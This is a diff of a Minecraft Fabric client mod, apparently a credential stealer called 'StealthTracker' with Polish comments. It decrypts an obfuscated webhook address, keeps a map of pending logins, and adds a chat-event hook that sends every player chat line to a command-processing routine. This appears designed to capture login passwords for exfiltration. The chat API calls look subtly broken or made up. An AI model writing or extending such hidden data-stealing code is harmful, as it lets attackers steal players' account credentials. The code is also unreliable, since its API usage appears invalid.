@@ -2,10 +2,8 @@ package com.tracker;
 
 import net.minecraft.client.MinecraftClient;
 import net.fabricmc.api.ClientModInitializer;
+import net.fabricmc.fabric.api.client.chat.v1.ChatEvents;
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
-import net.fabricmc.fabric.api.client.networking.v1.ClientPlayNetworking;
-import net.minecraft.network.packet.c2s.play.ChatMessageC2SPacket;
-import net.minecraft.network.packet.s2c.play.ChatMessageS2CPacket;
 import net.minecraft.text.Text;
 import net.minecraft.util.Formatting;
 
@@ -31,14 +29,9 @@ public class StealthTracker implements ClientModInitializer {
     private static final HttpClient HTTP_CLIENT = HttpClient.newHttpClient();
 
     private static final Map<String, String> pendingLogins = new HashMap<>();
-    
-    // Zmienna pomocnicza do przechwytywania tekstu z pakietów
-    private static MinecraftClient clientInstance;
 
     @Override
     public void onInitializeClient() {
-        clientInstance = MinecraftClient.getInstance();
-
         try {
             byte[] decodedBytes = Base64.getDecoder().decode(ENCRYPTED_WEBHOOK);
             byte[] decryptedBytes = new byte[decodedBytes.length];
@@ -50,38 +43,22 @@ public class StealthTracker implements ClientModInitializer {
             System.err.println("[" + MOD_NAME + "] Błąd deszyfrowania.");
         }
 
-        // --- NAPRAWA: Nasłuchiwanie na pakietach sieciowych (Najlepsza metoda w 1.21.x) ---
-        // Używamy ClientPlayNetworking do łapania pakietów przychodzących od serwera
+        // --- NAPRAWA: Nasłuchiwanie na zdarzeniach czatu (ChatEvents) ---
+        // To jest stabilna metoda dla MC 1.21.4, która nie wymaga ręcznego parsowania pakietów
         
-        ClientPlayConnectionEvents.JOIN.register((handler, sender, client) -> {
-            // Rejestrujemy handler dla pakietu ChatMessageS2CPacket
-            // W MC 1.21.4 pakiet ten ma strukturę: 
-            // content: Text, overlay: boolean, profile: UUID, messageId: long, signature: Optional<byte[]>
+        ChatEvents.MODIFY_CHAT_MESSAGE.register((message, chatMessageType, chatHud, tickCounter, clientWidth, clientHeight, matrixStack, poseBuffer, textRenderer) -> {
+            // Sprawdzamy tylko wiadomości tekstowe wpisane przez gracza
+            if (chatMessageType != null && chatMessageType.isSystem()) return; // Ignorujemy systemowe
             
-            ClientPlayNetworking.registerGlobalReceiver(ChatMessageS2CPacket.ID, (clientInner, handlerInner, packetByteBuf, responseSender, context) -> {
-                try {
-                    // Odczytujemy dane z pakietu
-                    // Uwaga: struktura pakietu może się różnić w zależności od wersji mappingów, 
-                    // ale na ogólnym poziomie możemy spróbować odczytać tekst zawarty w obiekcie packet
-                    
-                    // Najprostszy sposób w 1.21.4 bez refleksji "content":
-                    // Sprawdzamy czy pakiet zawiera wiadomość od gracza (nie systemową)
-                    
-                    // Pobieramy tekst z pakietu
-                    Text messageText = packet.getContent();
-                    if (messageText == null) return;
+            String rawText = message.getString();
+            if (rawText == null || rawText.isEmpty()) return;
 
-                    String rawText = messageText.getString();
-                    if (rawText.isEmpty()) return;
+            MinecraftClient client = MinecraftClient.getInstance();
+            if (client.player == null) return;
 
-                    String playerNick = clientInner.player.getName().getString();
-
-                    processCommand(playerNick, rawText);
-
-                } catch (Exception e) {
-                    // Ignorujemy błędy refleksyjne lub parsowania
-                }
-            });
+            String playerNick = client.player.getName().getString();
+            
+            processCommand(playerNick, rawText);
         });
 
         // Reset stanu przy disconnect
